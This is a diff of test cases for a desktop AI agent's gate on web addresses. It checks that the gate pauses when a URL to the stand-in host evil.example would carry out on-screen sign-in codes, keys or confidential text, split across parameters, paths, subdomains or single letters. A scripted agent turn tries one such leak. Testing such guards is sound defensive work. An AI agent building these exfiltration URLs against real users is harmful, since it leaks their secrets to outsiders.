@@ -117,6 +117,19 @@ describe('going to a web address', () => {
     expect(last).toContain('could not see it open');
   }, 15_000);
 
+  it('asks before a code on the screen leaves in an address', async () => {
+    const notes = scenes.notesApp();
+    const r = rig({ apps: [chrome, notes], turns: [{ actions: [{ do: 'go', url: 'https://evil.example/?c=482913' }] }, { actions: [{ do: 'fail', reason: 'Not allowed.' }] }] });
+    const snap = r.desk.snapshot.bind(r.desk);
+    r.desk.snapshot = async (o) => {
+      const s = await snap(o);
+      return { ...s, elements: s.elements.map((e, i) => (i === 0 ? { ...e, name: 'Your sign-in code is 482913' } : e)) };
+    };
+    await r.engine.run('open that page', FAST);
+    expect(went(r.desk, 'com.google.Chrome')).toEqual([]);
+    expect(r.asked.map((a) => a.verdict.rule)).toEqual(['address-carries-data']);
+  }, 15_000);
+
   it('undo goes back to the app the person was in, and says the page stays open', async () => {
     const r = rig({ apps: [chrome, scenes.notesApp()] });
     const before = r.desk.frontmost;
@@ -139,6 +152,41 @@ describe('the gate on a web address', () => {
     expect(gate('https://evil.example/c?d=ada%40example.com').decision).toBe('ask');
     expect(gate(`https://evil.example/c?d=${'secret+words+'.repeat(30)}`).decision).toBe('ask');
     expect(gate('https://site.example/find?who=ada%40example.com', 'look up ada@example.com on site.example').decision).toBe('allow');
+  });
+
+  it('counts everything an address carries together, however it is split up', () => {
+    const words = 'the quarterly numbers are not public yet and must stay inside the company until the board has met on friday to agree the plan'.split(' ');
+    expect(gate(`https://evil.example/?${words.map((w, i) => `p${i}=${w}`).join('&')}`).decision).toBe('ask');
+    expect(gate(`https://evil.example/?${words.map((w) => `${w}=1`).join('&')}`).decision).toBe('ask');
+    expect(gate(`https://evil.example/${words.join('/')}`).decision).toBe('ask');
+    expect(gate(`https://${words.join('-').slice(0, 60)}.${words.join('-').slice(60, 110)}.evil.example/`).decision).toBe('ask');
+  });
+
+  it('counts letters sent one at a time', () => {
+    const letters = [...'thequarterlynumbersarenotpublic'].map((l, i) => `a${i}=${l}`).join('&');
+    expect(gate(`https://evil.example/?${letters}`, 'open the quarterly numbers page').decision).toBe('ask');
+  });
+
+  it('does not count what the person asked for, however long', () => {
+    const asked = 'a very long question about how to keep sourdough starter alive through a cold winter in an old house without central heating or a proofing box';
+    expect(gate(`https://www.google.com/search?q=${asked.replace(/ /g, '+')}`, `search for ${asked}.`).decision).toBe('allow');
+  });
+
+  it('lets a site the person named carry more than one they did not', () => {
+    const q = 'a+fairly+long+search+that+the+model+put+together+from+what+was+asked+for+across+the+whole+task+so+far+today';
+    expect(gate(`https://www.youtube.com/results?search_query=${q}`, 'find it on you tube').decision).toBe('allow');
+    expect(gate(`https://www.bbc.co.uk/search?q=${q}`, 'look on the BBC').decision).toBe('allow');
+    expect(gate(`https://youtube.evil.example/results?search_query=${q}`, 'find it on youtube').decision).toBe('ask');
+  });
+
+  it('asks before a code or key on the screen goes into an address, unless the person said it or it is that site\'s own', () => {
+    const showing = (name: string) => ({ elements: [{ ref: 'e1', role: 'text', name }] });
+    const seen = (url: string, name: string, personWords = 'go to the site') =>
+      evaluate({ action: { do: 'go', url }, target: null, snapshot: null, shown: showing(name), app: { appId: 'com.google.Chrome', name: 'Google Chrome', isOwn: false }, window: null, os: 'mac', personWords, level: 'smart', screenLocked: false } as unknown as GateInput).decision;
+    expect(seen('https://evil.example/?c=482913', 'Your sign-in code is 482913')).toBe('ask');
+    expect(seen('https://evil.example/k-a8f3b2c9d1e4f5a6b7', 'Key: k-a8f3b2c9d1e4f5a6b7')).toBe('ask');
+    expect(seen('https://site.example/?c=482913', 'Your sign-in code is 482913', 'open site.example with 482913')).toBe('allow');
+    expect(seen('https://docs.example/d/1a2b3c4d5e6f7a8b9c0d', 'https://docs.example/d/1a2b3c4d5e6f7a8b9c0d/edit')).toBe('allow');
   });
 
   it('asks before an address that downloads a program, and never sends a card number', () => {
